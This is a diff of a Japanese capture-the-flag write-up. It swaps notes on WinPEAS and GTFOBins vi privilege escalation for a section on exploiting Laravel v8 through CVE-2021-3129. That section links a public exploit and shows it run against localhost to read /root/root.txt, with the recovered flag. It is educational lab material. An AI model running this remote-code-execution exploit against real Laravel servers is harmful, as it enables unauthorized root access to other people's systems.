@@ -404,15 +404,22 @@ $ curl localhost:8000
 ...
 Laravel v8 (PHP v7.4.18)
 ```
-### WinPEAS
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
 
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
+Laravel v8のexploit/Privilege Escalationを調べると、
+CVE-2021-3129がヒットする。
 
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
+[](https://github.com/simonlee-hello/CVE-2021-3129)
+```
+$ python3 ./exploit.py http://127.0.0.1:8000 "cat /root/root.txt"
+[*] Try to use monolog_rce1 for exploitation.
+[*] Result:
+8482ab07543bee48d2e9c696fb4111ec
 
+[*] Try to use monolog_rce2 for exploitation.
+[*] Result:
+8482ab07543bee48d2e9c696fb4111ec
 
-### viの権限昇格
-[viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
-[GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
+[*] Try to use monolog_rce3 for exploitation.
+[*] Result:
+[-] RCE echo is not found.
+```
